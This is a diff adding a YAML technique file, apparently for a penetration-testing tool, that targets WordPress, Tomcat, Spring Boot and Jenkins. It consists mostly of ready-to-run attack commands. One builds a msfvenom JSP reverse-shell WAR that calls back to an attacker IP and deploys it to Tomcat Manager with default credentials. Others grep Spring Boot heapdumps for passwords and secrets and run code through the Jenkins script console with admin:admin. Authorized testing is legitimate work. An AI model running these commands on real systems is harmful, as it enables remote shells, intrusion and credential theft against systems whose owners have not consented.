@@ -1,0 +1,72 @@
+id: cms-frameworks
+title: CMS, Frameworks & Enterprise Apps (WordPress, Tomcat, Jenkins, Spring)
+category: web
+description: Targeted attack vectors for common CMS platforms (WordPress, Joomla, Drupal), Java application servers (Tomcat, WebLogic), CI/CD pipelines (Jenkins), and modern frameworks (Spring Boot, Laravel).
+triggers:
+  ports:
+    - 80
+    - 443
+    - 8080
+    - 8443
+    - 8000
+    - 8088
+tags:
+  - cms
+  - wordpress
+  - tomcat
+  - jenkins
+  - spring-boot
+  - laravel
+  - wpscan
+techniques:
+  - id: cms-wordpress-wpscan
+    title: WordPress Vulnerability & Plugin Audit (WPScan)
+    phase: enumeration
+    purpose: Enumerate WordPress version, vulnerable active plugins, theme vulnerabilities, and valid usernames via WPScan.
+    commands:
+      - cmd: wpscan --url http://{{TARGET}}:{{PORT|80}}/ --enumerate p,t,u --api-token {{WPSCAN_API_TOKEN}} --plugins-detection aggressive
+    expectedOutput:
+      - '[+] WordPress version 5.8 identified'
+      - '[!] 3 vulnerabilities found for plugin: wp-file-manager'
+    commonMistakes:
+      - Free WPScan API tokens provide CVE descriptions. Without a token, only public component detection runs.
+    references:
+      - https://github.com/wpscanteam/wpscan
+  - id: cms-tomcat-war-upload
+    title: Apache Tomcat Manager WAR Reverse Shell Deployment
+    phase: exploitation
+    purpose: Authenticate to Tomcat Web Application Manager (`/manager/html`) with default credentials and deploy a malicious `.war` package containing a Java JSP reverse shell.
+    commands:
+      - cmd: msfvenom -p java/jsp_shell_reverse_tcp LHOST={{ATTACKER_IP}} LPORT=4444 -f war -o shell.war && curl -u '{{USERNAME|tomcat}}:{{PASSWORD|s3cret}}' -T shell.war "http://{{TARGET}}:{{PORT|8080}}/manager/text/deploy?path=/shell&update=true"
+    expectedOutput:
+      - OK - Deployed application at context path [/shell]
+    commonMistakes:
+      - Tomcat manager requires `manager-gui` or `manager-script` role.
+    references:
+      - https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/tomcat
+  - id: cms-spring-boot-actuators
+    title: Spring Boot Actuator HeapDump & Env Exploitation
+    phase: exploitation
+    purpose: Query exposed Spring Boot Actuator endpoints (`/actuator/heapdump`, `/actuator/env`, `/actuator/gateway`) to extract plaintext passwords or execute code via H2 RCE.
+    commands:
+      - cmd: curl -s http://{{TARGET}}:{{PORT|8080}}/actuator/env; curl -s -O http://{{TARGET}}:{{PORT|8080}}/actuator/heapdump; strings heapdump | grep -iE 'password|secret|key' | head -n 40
+    expectedOutput:
+      - '{"propertySources": [{"name": "systemEnvironment", "properties": {"DB_PASSWORD": {"value": "******"}}}]}'
+      - Cleartext database credentials recovered from memory heapdump strings
+    commonMistakes:
+      - In `/actuator/env`, passwords are masked with `******`. Download `/actuator/heapdump` to recover the unmasked plaintext strings.
+    references:
+      - https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/spring-actuators
+  - id: cms-jenkins-script-console-rce
+    title: Jenkins Groovy Script Console Remote Code Execution
+    phase: exploitation
+    purpose: Execute arbitrary Groovy code as SYSTEM / root via the administrative Jenkins Script Console (`/script`).
+    commands:
+      - cmd: curl -s -X POST -u '{{USERNAME|admin}}:{{PASSWORD|admin}}' -d 'script=println+"whoami".execute().text' http://{{TARGET}}:{{PORT|8080}}/script
+    expectedOutput:
+      - 'Result: nt authority\system'
+      - 'Result: jenkins'
+    commonMistakes:
+      - Requires CSRF crumb header if CSRF protection is enabled (`curl -s -u admin:password 'http://target:8080/crumbIssuer/api/json'`).
+    references:
+      - https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/jenkins
